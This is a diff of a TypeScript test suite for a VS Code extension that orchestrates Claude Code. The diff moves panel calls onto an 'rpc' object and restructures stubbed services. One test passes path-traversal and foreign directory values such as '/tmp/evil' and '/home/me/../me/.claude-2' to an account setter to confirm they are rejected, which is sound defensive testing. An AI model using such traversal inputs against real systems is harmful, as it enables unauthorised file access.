@@ -43,7 +43,7 @@ const load = loader._load;
 loader._load = function (this: unknown, request: string, ...rest: unknown[]) {
   return request === 'vscode' ? vscodeStub : load.call(this, request, ...rest);
 };
-const { DashboardPanel } = require('../src/panel') as typeof import('../src/panel');
+const { DashboardPanel } = require('../src/webview-panel') as typeof import('../src/webview-panel');
 const { TerminalSessions } = require('../src/terminals') as typeof import('../src/terminals');
 const { HookServer, TERMINAL_TOKEN_ENV } = require('../../core/src/hookserver') as typeof import('../../core/src/hookserver');
 
@@ -53,10 +53,10 @@ const { HookServer, TERMINAL_TOKEN_ENV } = require('../../core/src/hookserver') 
  */
 function terminalsFor(accountChoice: () => { dir: string | null }) {
   const hooks = new HookServer();
-  const terminals = new TerminalSessions(hooks);
+  const terminals = new TerminalSessions(hooks, { get: () => undefined, set: async () => {} });
   return {
     terminals,
-    terminalEnv: (dir: string | null | undefined = accountChoice().dir) => ({ PATH: process.env.PATH ?? null, CLAUDE_CONFIG_DIR: dir || null }),
+    accounts: { choice: accountChoice, terminalEnv: (dir: string | null | undefined = accountChoice().dir) => ({ PATH: process.env.PATH ?? null, CLAUDE_CONFIG_DIR: dir || null }) },
     close: () => (terminals.dispose(), hooks.dispose()),
   };
 }
@@ -141,7 +141,7 @@ test('panel: a folder without library.yaml becomes a library once you say so', a
   vscodeStub.window.showOpenDialog = async () => [{ fsPath: lib }];
   vscodeStub.window.showInformationMessage = async (_m: string, _o: unknown, ...items: string[]) => items[items.length - 1];
   const p = Object.assign(Object.create(DashboardPanel.prototype) as InstanceType<typeof DashboardPanel>, { orch: { root: ws } });
-  const r = await p.$addLibrary();
+  const r = await p.rpc.$addLibrary();
   assert.ok(r.added, JSON.stringify(r));
   assert.ok(fs.existsSync(path.join(lib, 'library.yaml')), 'library.yaml is written');
   assert.match(fs.readFileSync(path.join(ws, '.claudestrator', 'config.yaml'), 'utf8'), /libraries:\n\s+- \.\.\/agents-lib/);
@@ -198,7 +198,7 @@ test('panel: the page gets the streamed output of the task it shows, and of no o
   engine!({ name: 'output', data: { taskId: 'A', key: 'k', item } });
   await flushed();
   assert.equal(posted.length, 0, 'the page shows no task');
-  await p.$view({ taskId: 'B' });
+  await p.rpc.$view({ taskId: 'B' });
   engine!({ name: 'output', data: { taskId: 'A', key: 'k', item } });
   engine!({ name: 'output', data: { taskId: 'B', key: 'k', item } });
   await flushed();
@@ -217,12 +217,12 @@ test('panel: Continue in terminal runs Claude itself, so no shell reads a path w
   const t = terminalsFor(accountChoice);
   try {
     for (const claude of ['C:\\Program Files\\Claude\\claude.exe', 'C:\\Users\\me\\AppData\\Roaming\\npm\\claude.cmd']) {
-      const p = Object.assign(Object.create(DashboardPanel.prototype) as InstanceType<typeof DashboardPanel>, { orch: { engine: { svc: { state: async () => ({ source: { kind: 'text', text: 'x' } }) } }, root: 'C:\\ws', claudeCommand: () => claude, accountChoice, ...t } });
-      await p.$resumeTerminal({ taskId: 'T-1', key: 'k' });
+      const p = Object.assign(Object.create(DashboardPanel.prototype) as InstanceType<typeof DashboardPanel>, { orch: { engine: { svc: { state: async () => ({ source: { kind: 'text', text: 'x' } }) } }, root: 'C:\\ws', health: { claudeCommand: () => claude }, ...t } });
+      await p.rpc.$resumeTerminal({ taskId: 'T-1', key: 'k' });
     }
     setShim('C:\\npm global\\claude.cmd', { file: 'C:\\Program Files\\nodejs\\node.exe', args: ['C:\\npm global\\node_modules\\@anthropic-ai\\claude-code\\cli.js'] });
-    const p = Object.assign(Object.create(DashboardPanel.prototype) as InstanceType<typeof DashboardPanel>, { orch: { engine: { svc: { state: async () => ({ source: { kind: 'text', text: 'x' } }) } }, root: 'C:\\ws', claudeCommand: () => 'C:\\npm global\\claude.cmd', accountChoice, ...t } });
-    await p.$resumeTerminal({ taskId: 'T-1', key: 'k' });
+    const p = Object.assign(Object.create(DashboardPanel.prototype) as InstanceType<typeof DashboardPanel>, { orch: { engine: { svc: { state: async () => ({ source: { kind: 'text', text: 'x' } }) } }, root: 'C:\\ws', health: { claudeCommand: () => 'C:\\npm global\\claude.cmd' }, ...t } });
+    await p.rpc.$resumeTerminal({ taskId: 'T-1', key: 'k' });
     assert.deepEqual(
       t.terminals.list('T-1').map((s) => [s.kind, s.title, s.repo, s.state]),
       [0, 1, 2].map(() => ['continue', 'Claude · developer@api', 'api', 'starting']),
@@ -261,12 +261,12 @@ test('panel: Fix in chat opens Claude in the repo of the failure, with it as the
   const accountChoice = () => ({ dir: '/home/me/.claude-work' });
   const t = terminalsFor(accountChoice);
   const p = Object.assign(Object.create(DashboardPanel.prototype) as InstanceType<typeof DashboardPanel>, {
-    orch: { engine, root: ws, claudeCommand: () => '/usr/local/bin/claude', accountChoice, config: async () => ({ ok: false }), ...t },
+    orch: { engine, root: ws, health: { claudeCommand: () => '/usr/local/bin/claude' }, config: async () => ({ ok: false }), ...t },
   });
   /** The arguments after the prompt, the settings in their place: they are checked on their own. */
   const rest = (args: string[]) => args.slice(1).map((a, i, all) => (all[i - 1] === '--settings' ? '<settings>' : a));
   try {
-    await p.$fixInChat({ taskId: 'T-1', model: 'sonnet', effort: 'high' });
+    await p.rpc.$fixInChat({ taskId: 'T-1', model: 'sonnet', effort: 'high' });
     const [o] = opened;
     assert.equal(o!.shellPath, '/usr/local/bin/claude', 'Claude itself, no shell');
     const args = o!.shellArgs as string[];
@@ -281,25 +281,25 @@ test('panel: Fix in chat opens Claude in the repo of the failure, with it as the
 
     // The account's defaults add nothing; a repo folder that is gone leaves the chat in the workspace.
     fs.rmSync(path.join(ws, 'api'), { recursive: true });
-    await p.$fixInChat({ taskId: 'T-1', model: 'inherit' });
+    await p.rpc.$fixInChat({ taskId: 'T-1', model: 'inherit' });
     assert.deepEqual(rest(opened[1]!.shellArgs as string[]), ['--settings', '<settings>', '--add-dir', path.join(ws, 'web')]);
     assert.equal(opened[1]!.cwd, ws);
 
     // A failed run's error, once the task waits at no question.
     checkpoint = null;
     shown = { status: { key: 'failed' }, error: { code: 'wrong_branch', message: 'web is on main, not the task branch feat/T-1-risk' } };
-    await p.$fixInChat({ taskId: 'T-1' });
+    await p.rpc.$fixInChat({ taskId: 'T-1' });
     assert.match((opened[2]!.shellArgs as string[])[0]!, /stopped: the run failed\.[\s\S]*web is on main/);
 
     // Nothing to fix: a decision, a sign-in, a task that did not fail. No terminal, and no push context read for it.
     contexts.length = 0;
     checkpoint = { id: 'confirm-push', at: 'now' };
     shown = { status: { key: 'waiting' }, error: null };
-    await assert.rejects(() => p.$fixInChat({ taskId: 'T-1' }), /T-1 has no failure to fix right now/);
+    await assert.rejects(() => p.rpc.$fixInChat({ taskId: 'T-1' }), /T-1 has no failure to fix right now/);
     assert.deepEqual(contexts, [], "a push's context runs git in every repo: not read for nothing");
     checkpoint = null;
     shown = { status: { key: 'failed' }, error: { code: 'claude_login', message: 'signed out' } };
-    await assert.rejects(() => p.$fixInChat({ taskId: 'T-1' }), /no failure to fix/);
+    await assert.rejects(() => p.rpc.$fixInChat({ taskId: 'T-1' }), /no failure to fix/);
     assert.equal(opened.length, 3);
   } finally {
     viewModule.detail = detail;
@@ -320,14 +320,14 @@ test("panel: a pull request's terminals load only the user's settings, as its ag
   const t = terminalsFor(accountChoice);
   const panelOf = (source: unknown) =>
     Object.assign(Object.create(DashboardPanel.prototype) as InstanceType<typeof DashboardPanel>, {
-      orch: { engine: { layout: workspaceLayout(ws), svc: { state: async () => ({ taskId: 'T-1', source, gitMode: 'branch', repos: [{ name: 'api' }], checkpoint: null }) } }, root: ws, claudeCommand: () => '/usr/local/bin/claude', accountChoice, config: async () => ({ ok: false }), ...t },
+      orch: { engine: { layout: workspaceLayout(ws), svc: { state: async () => ({ taskId: 'T-1', source, gitMode: 'branch', repos: [{ name: 'api' }], checkpoint: null }) } }, root: ws, health: { claudeCommand: () => '/usr/local/bin/claude' }, config: async () => ({ ok: false }), ...t },
     });
   const sourcesOf = (args: string[]): string[] => args.flatMap((a, i) => (args[i - 1] === '--setting-sources' ? [a] : []));
   try {
-    await panelOf({ kind: 'pr', url: 'https://github.com/o/r/pull/1' }).$resumeTerminal({ taskId: 'T-1', key: 'k' });
-    await panelOf({ kind: 'pr', url: 'https://github.com/o/r/pull/1' }).$fixInChat({ taskId: 'T-1' });
-    await panelOf({ kind: 'text', text: 'x' }).$resumeTerminal({ taskId: 'T-1', key: 'k' });
-    await panelOf({ kind: 'text', text: 'x' }).$fixInChat({ taskId: 'T-1' });
+    await panelOf({ kind: 'pr', url: 'https://github.com/o/r/pull/1' }).rpc.$resumeTerminal({ taskId: 'T-1', key: 'k' });
+    await panelOf({ kind: 'pr', url: 'https://github.com/o/r/pull/1' }).rpc.$fixInChat({ taskId: 'T-1' });
+    await panelOf({ kind: 'text', text: 'x' }).rpc.$resumeTerminal({ taskId: 'T-1', key: 'k' });
+    await panelOf({ kind: 'text', text: 'x' }).rpc.$fixInChat({ taskId: 'T-1' });
     assert.deepEqual(opened.map((o) => sourcesOf(o.shellArgs as string[])), [['user'], ['user'], [], []], "only a pull request's terminals are held to the user's settings");
   } finally {
     viewModule.detail = detail;
@@ -356,15 +356,15 @@ test("panel: Fix in terminal after a pull request's review opens Claude in the w
             return tree;
           },
         },
-        root: ws, claudeCommand: () => '/usr/local/bin/claude', accountChoice, config: async () => config, ...t,
+        root: ws, health: { claudeCommand: () => '/usr/local/bin/claude' }, config: async () => config, ...t,
       },
     });
   try {
-    await assert.rejects(panelOf({ source: { kind: 'pr' }, spec: { pr } }).$fixReview({ taskId: 'api-pr-12' }), /git fetch origin pull\/12\/head failed/, 'no terminal without its worktree');
+    await assert.rejects(panelOf({ source: { kind: 'pr' }, spec: { pr } }).rpc.$fixReview({ taskId: 'api-pr-12' }), /git fetch origin pull\/12\/head failed/, 'no terminal without its worktree');
     assert.equal(opened.length, 0);
     fs.mkdirSync(tree, { recursive: true });
-    await assert.rejects(panelOf({ source: { kind: 'text', text: 'x' } }).$fixReview({ taskId: 'api-pr-12' }), /not the review of a pull request/);
-    await panelOf({ source: { kind: 'pr' }, spec: { pr } }).$fixReview({ taskId: 'api-pr-12', model: 'opus', effort: 'high' });
+    await assert.rejects(panelOf({ source: { kind: 'text', text: 'x' } }).rpc.$fixReview({ taskId: 'api-pr-12' }), /not the review of a pull request/);
+    await panelOf({ source: { kind: 'pr' }, spec: { pr } }).rpc.$fixReview({ taskId: 'api-pr-12', model: 'opus', effort: 'high' });
     const o = opened[0]!;
     const args = o.shellArgs as string[];
     assert.equal(o.cwd, tree);
@@ -376,8 +376,8 @@ test("panel: Fix in terminal after a pull request's review opens Claude in the w
     assert.deepEqual(t.terminals.list('api-pr-12').map((x) => x.kind), ['review-fix']);
     assert.match(args[0]!, /name no AI in the commit message/, 'as the config says');
 
-    await panelOf({ source: { kind: 'pr' }, spec: { pr } }, { ok: true, config: { policy: { forbidAiAttribution: false } } }).$fixReview({ taskId: 'api-pr-12' });
-    await panelOf({ source: { kind: 'pr' }, spec: { pr } }, { ok: false, error: 'config.yaml: bad' }).$fixReview({ taskId: 'api-pr-12' });
+    await panelOf({ source: { kind: 'pr' }, spec: { pr } }, { ok: true, config: { policy: { forbidAiAttribution: false } } }).rpc.$fixReview({ taskId: 'api-pr-12' });
+    await panelOf({ source: { kind: 'pr' }, spec: { pr } }, { ok: false, error: 'config.yaml: bad' }).rpc.$fixReview({ taskId: 'api-pr-12' });
     const [allowed, unread] = opened.slice(1).map((o) => (o.shellArgs as string[])[0]!);
     assert.doesNotMatch(allowed!, /name no AI/, 'the config allows it');
     assert.match(unread!, /name no AI in the commit message/, 'a config that cannot be read: the careful side, no AI named');
@@ -407,17 +407,17 @@ test("panel: Refine in terminal resumes the planner's session over the plan's fi
           svc: { state: async () => ({ taskId: 'T-9', source: { kind: 'text', text: 'x' }, gitMode: 'branch', repos: [{ name: 'api' }], checkpoint: waiting, ...state }), dir: (id: string) => path.join(ws, '.orch', 'tasks', id) },
           checkpointContext: async () => ({ format: 'markdown', text: '## Plan', file: 'plan/planner.md' }),
         },
-        root: ws, claudeCommand: () => '/usr/local/bin/claude', accountChoice, config: async () => ({ ok: false, error: 'x' }), ...t,
+        root: ws, health: { claudeCommand: () => '/usr/local/bin/claude' }, config: async () => ({ ok: false, error: 'x' }), ...t,
       },
     });
   try {
-    await assert.rejects(panelOf({ checkpoint: { id: 'confirm-push', at: 'now' } }).$refinePlan({ taskId: 'T-9' }), /no plan waiting for your approval/);
-    await assert.rejects(panelOf({ checkpoint: null }).$refinePlan({ taskId: 'T-9' }), /no plan waiting for your approval/);
+    await assert.rejects(panelOf({ checkpoint: { id: 'confirm-push', at: 'now' } }).rpc.$refinePlan({ taskId: 'T-9' }), /no plan waiting for your approval/);
+    await assert.rejects(panelOf({ checkpoint: null }).rpc.$refinePlan({ taskId: 'T-9' }), /no plan waiting for your approval/);
     assert.equal(opened.length, 0);
 
     // The planner's session, in its folder, under its account: it knows what it read.
     steps = [{ key: 'a', agent: 'developer', sessionId: 'ffffffff-0000-0000-0000-000000000000', cwd: ws }, { key: 'b', agent: 'planner', sessionId: session, cwd: ws, configDir: '/home/me/.claude-work' }];
-    await panelOf({}).$refinePlan({ taskId: 'T-9' });
+    await panelOf({}).rpc.$refinePlan({ taskId: 'T-9' });
     let o = opened[0]!;
     let args = o.shellArgs as string[];
     assert.equal(o.name, 'Plan · T-9');
@@ -432,7 +432,7 @@ test("panel: Refine in terminal resumes the planner's session over the plan's fi
 
     // No session to go back to (or its folder is gone): a new one, with the task's repos to read.
     steps = [{ key: 'b', agent: 'planner', sessionId: session, cwd: path.join(ws, 'gone') }];
-    await panelOf({}).$refinePlan({ taskId: 'T-9' });
+    await panelOf({}).rpc.$refinePlan({ taskId: 'T-9' });
     o = opened[1]!;
     args = o.shellArgs as string[];
     assert.match(args[0]!, /^Let's talk over the plan/);
@@ -442,7 +442,7 @@ test("panel: Refine in terminal resumes the planner's session over the plan's fi
     assert.equal((o.env as Record<string, string>).CLAUDE_CONFIG_DIR, '/home/me/.claude');
 
     // A pull request's own settings stay out, as for its agents.
-    await panelOf({ source: { kind: 'pr', url: 'https://github.com/o/r/pull/1' } }).$refinePlan({ taskId: 'T-9' });
+    await panelOf({ source: { kind: 'pr', url: 'https://github.com/o/r/pull/1' } }).rpc.$refinePlan({ taskId: 'T-9' });
     assert.deepEqual((opened[2]!.shellArgs as string[]).slice(-2), ['--setting-sources', 'user']);
   } finally {
     viewModule.detail = detail;
@@ -460,16 +460,16 @@ test('panel: the task screen says where its failure has a Fix in chat', async ()
     svc: { exists: async () => true, state: async () => ({ checkpoint, pipeline: { stages: [], reviewLoop: null } }), readArtifact: async () => '' },
     checkpointContext: async () => ({ format: 'log', text: 'lint: 1 error' }),
   };
-  const p = Object.assign(Object.create(DashboardPanel.prototype) as InstanceType<typeof DashboardPanel>, { orch: { engine, keepAwake: { of: (id: string) => (id === 'T-1' ? { until: null } : null) }, terminals: { list: () => [] }, pendingPermissions: () => [] }, pipelineEdit: async () => null });
+  const p = Object.assign(Object.create(DashboardPanel.prototype) as InstanceType<typeof DashboardPanel>, { orch: { engine, health: { keepAwake: { of: (id: string) => (id === 'T-1' ? { until: null } : null) } }, terminals: { list: () => [] }, pendingPermissions: () => [] }, pipelineEdit: async () => null });
   try {
-    const screen = await p.$task({ taskId: 'T-1' });
+    const screen = await p.rpc.$task({ taskId: 'T-1' });
     assert.equal(screen.fix, 'checkpoint');
     assert.deepEqual(screen.awake, { until: null }, 'whether it keeps the computer awake, for its menu');
     checkpoint = { id: 'approve-plan', at: 'now' };
-    assert.equal((await p.$task({ taskId: 'T-1' })).fix, null, 'a decision');
+    assert.equal((await p.rpc.$task({ taskId: 'T-1' })).fix, null, 'a decision');
     checkpoint = null;
     shown = { status: { key: 'failed' }, error: { message: 'api is on main' } };
-    assert.equal((await p.$task({ taskId: 'T-1' })).fix, 'error');
+    assert.equal((await p.rpc.$task({ taskId: 'T-1' })).fix, 'error');
   } finally {
     viewModule.detail = detail;
   }
@@ -485,12 +485,12 @@ test('panel: a finished task whose screen is in view is no longer new; a hidden 
     seen: { see: (taskId: string, at: string) => void seen.push([taskId, at]) },
   };
   const view = { visible: false };
-  const p = Object.assign(Object.create(DashboardPanel.prototype) as InstanceType<typeof DashboardPanel>, { view, orch: { engine, keepAwake: { of: () => null }, terminals: { list: () => [] }, pendingPermissions: () => [] }, pipelineEdit: async () => null });
+  const p = Object.assign(Object.create(DashboardPanel.prototype) as InstanceType<typeof DashboardPanel>, { view, orch: { engine, health: { keepAwake: { of: () => null } }, terminals: { list: () => [] }, pendingPermissions: () => [] }, pipelineEdit: async () => null });
   try {
-    await p.$task({ taskId: 'T-1' });
+    await p.rpc.$task({ taskId: 'T-1' });
     assert.deepEqual(seen, [], 'a hidden panel: nobody looked');
     view.visible = true;
-    const screen = await p.$task({ taskId: 'T-1' });
+    const screen = await p.rpc.$task({ taskId: 'T-1' });
     assert.deepEqual(seen, [['T-1', '2026-11-30T10:00:00.000Z']], 'seen as it is now');
     assert.equal(screen.unseen, false, 'and the screen says so at once');
   } finally {
@@ -506,18 +506,18 @@ test('panel: an earlier config.yaml is put back only once you confirm, and the o
   const cfg = require('../../core/src/config') as typeof import('../../core/src/config');
   await cfg.editProjectConfig(ws, (doc) => doc.setIn(['baseBranch'], 'develop'));
   const p = Object.assign(Object.create(DashboardPanel.prototype) as InstanceType<typeof DashboardPanel>, { orch: { root: ws } });
-  const [snap] = (await p.$configSnapshots()).project;
+  const [snap] = (await p.rpc.$configSnapshots()).project;
   assert.ok(snap);
   const asked: string[] = [];
   let answer: string | undefined = undefined; // dismissed, as Esc leaves it
   vscodeStub.window.showWarningMessage = async (text: string) => (asked.push(text), answer);
-  assert.deepEqual(await p.$restoreConfigSnapshot({ scope: 'project', name: snap.name }), { restored: false });
+  assert.deepEqual(await p.rpc.$restoreConfigSnapshot({ scope: 'project', name: snap.name }), { restored: false });
   assert.match(asked[0]!, /^Put this project's config\.yaml back as it was on /);
   assert.equal(fs.readFileSync(file, 'utf8'), 'baseBranch: develop\n', 'not without your yes');
   answer = 'Restore';
-  assert.deepEqual(await p.$restoreConfigSnapshot({ scope: 'project', name: snap.name }), { restored: true });
+  assert.deepEqual(await p.rpc.$restoreConfigSnapshot({ scope: 'project', name: snap.name }), { restored: true });
   assert.equal(fs.readFileSync(file, 'utf8'), 'baseBranch: main\n');
-  assert.equal((await p.$configSnapshots()).project.length, 2);
+  assert.equal((await p.rpc.$configSnapshots()).project.length, 2);
 });
 
 test('panel: the Repos page lists a repo’s services without their variables, and approves only what the engine found waiting', async () => {
@@ -533,12 +533,12 @@ test('panel: the Repos page lists a repo’s services without their variables, a
   };
   const config = { repos: { api: { name: 'api', path: 'api', baseBranch: 'main', gates: [], services: [service] } }, context: [], baseBranch: 'main', repoSets: {} };
   const p = Object.assign(Object.create(DashboardPanel.prototype) as InstanceType<typeof DashboardPanel>, { orch: { root: ws, engine, config: async () => ({ ok: true, config }) } });
-  const data = await p.$repos();
+  const data = await p.rpc.$repos();
   const repo = data.repos[0]!;
   assert.deepEqual(repo.services, [{ name: 'db', run: 'docker compose up', from: 'project', state: 'ready' }]);
   assert.deepEqual(repo.servicesWaiting, waiting);
   assert.doesNotMatch(JSON.stringify(data), /secret/, 'a variable may hold a password: it stays with the host');
-  await p.$approveServices({ taskId: 'checks:api' });
+  await p.rpc.$approveServices({ taskId: 'checks:api' });
   assert.deepEqual(approved, ['checks:api']);
 });
 
@@ -589,7 +589,7 @@ test('panel: a page still loading starts on the last screen asked for, not the f
   Object.assign(p, { booted: false, initialRoute: { name: 'task', taskId: 'A' }, context: { extension: { packageJSON: { version: '1.0.0' } } } });
   p.navigate({ name: 'task', taskId: 'B' });
   assert.deepEqual(posted, [], 'nothing goes to a page that does not listen yet');
-  assert.deepEqual((await p.$boot()).route, { name: 'task', taskId: 'B' });
+  assert.deepEqual((await p.rpc.$boot()).route, { name: 'task', taskId: 'B' });
   p.navigate({ name: 'task', taskId: 'C' });
   assert.deepEqual(posted, [{ type: 'navigate', route: { name: 'task', taskId: 'C' } }], 'a booted page is sent there');
 });
@@ -598,36 +598,31 @@ test("panel: a deleted task's screen hears so, and goes home", async () => {
   const { p } = panel();
   const svc = { exists: async () => false };
   Object.assign(p, { orch: { engine: { svc } }, viewing: 'T-1' });
-  await assert.rejects(() => p.$task({ taskId: 'T-1' }), (e: { code?: string }) => e.code === 'no_task');
+  await assert.rejects(() => p.rpc.$task({ taskId: 'T-1' }), (e: { code?: string }) => e.code === 'no_task');
 });
 
 /** A panel over an orchestrator with only what Settings and the tools' health read. */
 function integrationsPanel(orch: Record<string, unknown>) {
   const base = {
-    health: null,
-    token: undefined,
-    bitbucketToken: undefined,
-    atlassianAuth: () => null,
-    bitbucketAuth: () => null,
-    accounts: async () => [],
-    account: async () => null,
-    mcpIntakeServer: async () => null,
-    telegramSettings: async () => ({ hasToken: false, bot: null, paired: null, code: null, state: null, app: null, tunnel: 'cloudflared', server: { host: '', url: '', port: 8787 } }),
-    ensureReady: async () => {},
+    telegram: { settings: async () => ({ hasToken: false, bot: null, paired: null, code: null, state: null, app: null, tunnel: 'cloudflared', server: { host: '', url: '', port: 8787 } }) },
   };
-  return Object.assign(Object.create(DashboardPanel.prototype) as InstanceType<typeof DashboardPanel>, { orch: { ...base, root: '/ws', ...orch } });
+  const credentials = { hasAtlassianToken: false, hasBitbucketToken: false, atlassianAuth: () => null, bitbucketAuth: () => null, ...(orch.credentials as object | undefined) };
+  const accounts = { list: async () => [], current: async () => null, limits: async () => null, ...(orch.accounts as object | undefined) };
+  const health = { current: null, awakeTool: null, defaults: null, ensureReady: async () => {}, ...(orch.health as object | undefined) };
+  const mcp = { state: { servers: [], checking: false, checkedAt: null, error: null }, intakeServer: async () => null, ...(orch.mcp as object | undefined) };
+  return Object.assign(Object.create(DashboardPanel.prototype) as InstanceType<typeof DashboardPanel>, { orch: { ...base, root: '/ws', ...orch, credentials, mcp, health, accounts } });
 }
 
 test('panel: only an account the host found is chosen (a folder with settings.json runs hooks); none picks the default', async () => {
   const chosen: (string | null | undefined)[] = [];
   const listed = [{ dir: '/home/me/.claude', label: 'default' }, { dir: '/home/me/.claude-2', label: 'work' }];
-  const p = integrationsPanel({ accounts: async () => listed, setAccount: async (d?: string | null) => void chosen.push(d), account: async () => 'account' });
-  assert.equal(await p.$setAccount({ dir: '/home/me/.claude-2' }), 'account');
-  assert.equal(await p.$setAccount({ dir: '' }), 'account', 'the default');
-  await p.$setAccount({ dir: null });
-  await p.$setAccount({});
+  const p = integrationsPanel({ accounts: { list: async () => listed, set: async (d?: string | null) => void chosen.push(d), current: async () => 'account' } });
+  assert.equal(await p.rpc.$setAccount({ dir: '/home/me/.claude-2' }), 'account');
+  assert.equal(await p.rpc.$setAccount({ dir: '' }), 'account', 'the default');
+  await p.rpc.$setAccount({ dir: null });
+  await p.rpc.$setAccount({});
   for (const dir of ['/tmp/evil', '/home/me/.claude-3', '/home/me/.claude-2/', '/home/me/../me/.claude-2', '/home/me/.claude/..']) {
-    await assert.rejects(() => p.$setAccount({ dir }), /not one of the Claude Code accounts/, dir);
+    await assert.rejects(() => p.rpc.$setAccount({ dir }), /not one of the Claude Code accounts/, dir);
   }
   assert.deepEqual(chosen, ['/home/me/.claude-2', '', null, undefined], 'nothing else was written');
 });
@@ -637,16 +632,16 @@ test('panel: Settings say whether Bitbucket has a token, from storage or the env
   const env = process.env.BITBUCKET_API_TOKEN;
   delete process.env.BITBUCKET_API_TOKEN;
   try {
-    const none = (await integrationsPanel({}).$settings()) as SettingsData;
+    const none = (await integrationsPanel({}).rpc.$settings()) as SettingsData;
     assert.deepEqual(none.bitbucket, { email: '', hasToken: false, fromEnv: false, connected: false });
 
     settingValues.set('bitbucket.email', 'ci@acme.com');
-    const saved = (await integrationsPanel({ bitbucketToken: 'bb-secret', bitbucketAuth: () => ({ email: 'ci@acme.com', token: 'bb-secret' }) }).$settings()) as SettingsData;
+    const saved = (await integrationsPanel({ credentials: { hasBitbucketToken: true, bitbucketAuth: () => ({ email: 'ci@acme.com', token: 'bb-secret' }) } }).rpc.$settings()) as SettingsData;
     assert.deepEqual(saved.bitbucket, { email: 'ci@acme.com', hasToken: true, fromEnv: false, connected: true });
     assert.ok(!JSON.stringify(saved).includes('bb-secret'), 'the page never gets the token');
 
     process.env.BITBUCKET_API_TOKEN = 'from-env';
-    const fromEnv = (await integrationsPanel({ bitbucketAuth: () => ({ email: 'ci@acme.com', token: 'from-env' }) }).$settings()) as SettingsData;
+    const fromEnv = (await integrationsPanel({ credentials: { bitbucketAuth: () => ({ email: 'ci@acme.com', token: 'from-env' }) } }).rpc.$settings()) as SettingsData;
     assert.deepEqual(fromEnv.bitbucket, { email: 'ci@acme.com', hasToken: false, fromEnv: true, connected: true });
   } finally {
     if (env === undefined) delete process.env.BITBUCKET_API_TOKEN;
@@ -662,16 +657,16 @@ test('panel: the MCP servers you hide are kept on this machine and left out of t
     { name: 'jenkins', scope: 'user', state: 'failed' },
   ];
   const checkedAt = new Date().toISOString();
-  const p = integrationsPanel({ mcp: { servers, checking: false, checkedAt, error: null }, mcpState: () => ({ servers, checking: false, checkedAt, error: null }), health: { claude: {}, git: {}, gh: {}, glab: {} } });
+  const p = integrationsPanel({ mcp: { state: { servers, checking: false, checkedAt, error: null }, view: () => ({ servers, checking: false, checkedAt, error: null }) }, health: { current: { claude: {}, git: {}, gh: {}, glab: {} } } });
   Object.assign(p, { context: { globalState: { get: (k: string) => stored.get(k), update: async (k: string, v: unknown) => void stored.set(k, v) } } });
 
-  await p.$setMcpHidden({ name: 'jenkins', hidden: true });
-  await p.$setMcpHidden({ name: 'claude.ai Asana', hidden: true });
-  await p.$setMcpHidden({ name: 'jenkins', hidden: true });
+  await p.rpc.$setMcpHidden({ name: 'jenkins', hidden: true });
+  await p.rpc.$setMcpHidden({ name: 'claude.ai Asana', hidden: true });
+  await p.rpc.$setMcpHidden({ name: 'jenkins', hidden: true });
   assert.deepEqual(p.mcpHidden(), ['claude.ai Asana', 'jenkins'], 'once each');
-  assert.deepEqual((await p.$mcp({})).hidden, ['claude.ai Asana', 'jenkins'], 'the Integrations page lists them apart');
+  assert.deepEqual((await p.rpc.$mcp({})).hidden, ['claude.ai Asana', 'jenkins'], 'the Integrations page lists them apart');
 
-  await p.$setMcpHidden({ name: 'claude.ai Asana', hidden: false });
+  await p.rpc.$setMcpHidden({ name: 'claude.ai Asana', hidden: false });
   assert.deepEqual(p.mcpHidden(), ['jenkins']);
 
   stored.set('claudestrator.mcpHidden', ['jenkins', 7, null]);
@@ -682,23 +677,23 @@ test('panel: a task started to keep the computer awake does so, and the choice c
   const calls: unknown[][] = [];
   const setAwake = (...a: unknown[]) => void calls.push(['setAwake', ...a]);
   const engine = { start: async () => ({ taskId: 'T-1', created: true }), launch: () => {} };
-  const p = integrationsPanel({ engine, setAwake, health: { claude: { ok: true } } });
-  await p.$start({ text: 'fix it', awake: { minutes: 120 } });
-  await p.$start({ text: 'and this' });
-  await p.$setAwake({ taskId: 'T-1', awake: { minutes: null } });
-  await p.$setAwake({ taskId: 'T-1', awake: null });
+  const p = integrationsPanel({ engine, setAwake, health: { current: { claude: { ok: true } } } });
+  await p.rpc.$start({ text: 'fix it', awake: { minutes: 120 } });
+  await p.rpc.$start({ text: 'and this' });
+  await p.rpc.$setAwake({ taskId: 'T-1', awake: { minutes: null } });
+  await p.rpc.$setAwake({ taskId: 'T-1', awake: null });
   assert.deepEqual(calls, [['setAwake', 'T-1', { minutes: 120 }], ['setAwake', 'T-1', { minutes: null }], ['setAwake', 'T-1', null]], 'a task started without it keeps nothing awake');
 });
 
 test("panel: a skill goes into the account's skills folder or the project's, and leaves it once you confirm", async () => {
   const account = fs.mkdtempSync(path.join(os.tmpdir(), 'cs-skill-acc-'));
   const ws = fs.mkdtempSync(path.join(os.tmpdir(), 'cs-skill-ws-'));
-  const p = integrationsPanel({ root: ws, accountChoice: () => ({ dir: account }) });
-  const states = async () => (await p.$skills()).filter((k) => k.name === 'claudestrator-library').map((k) => [k.user.state, k.project?.state]);
+  const p = integrationsPanel({ root: ws, accounts: { choice: () => ({ dir: account }) } });
+  const states = async () => (await p.rpc.$skills()).filter((k) => k.name === 'claudestrator-library').map((k) => [k.user.state, k.project?.state]);
   assert.deepEqual(await states(), [['absent', 'absent']]);
 
-  await p.$addSkill({ name: 'claudestrator-library', scope: 'user' });
-  await p.$addSkill({ name: 'claudestrator-library', scope: 'project' });
+  await p.rpc.$addSkill({ name: 'claudestrator-library', scope: 'user' });
+  await p.rpc.$addSkill({ name: 'claudestrator-library', scope: 'project' });
   assert.ok(fs.existsSync(path.join(account, 'skills', 'claudestrator-library', 'SKILL.md')), 'the account the agents use, ~/.claude by default');
   assert.ok(fs.existsSync(path.join(ws, '.claude', 'skills', 'claudestrator-library', 'SKILL.md')));
   assert.deepEqual(await states(), [['current', 'current']]);
@@ -706,8 +701,8 @@ test("panel: a skill goes into the account's skills folder or the project's, and
   // The dialog's answers, in turn: dismissed, then Remove.
   const answers: (string | undefined)[] = [undefined, 'Remove'];
   vscodeStub.window.showWarningMessage = async () => answers.shift();
-  assert.deepEqual(await p.$removeSkill({ name: 'claudestrator-library', scope: 'project' }), { removed: false }, 'not without your yes');
-  assert.deepEqual(await p.$removeSkill({ name: 'claudestrator-library', scope: 'project' }), { removed: true });
+  assert.deepEqual(await p.rpc.$removeSkill({ name: 'claudestrator-library', scope: 'project' }), { removed: false }, 'not without your yes');
+  assert.deepEqual(await p.rpc.$removeSkill({ name: 'claudestrator-library', scope: 'project' }), { removed: true });
   assert.deepEqual(await states(), [['current', 'absent']]);
   delete vscodeStub.window.showWarningMessage;
 });
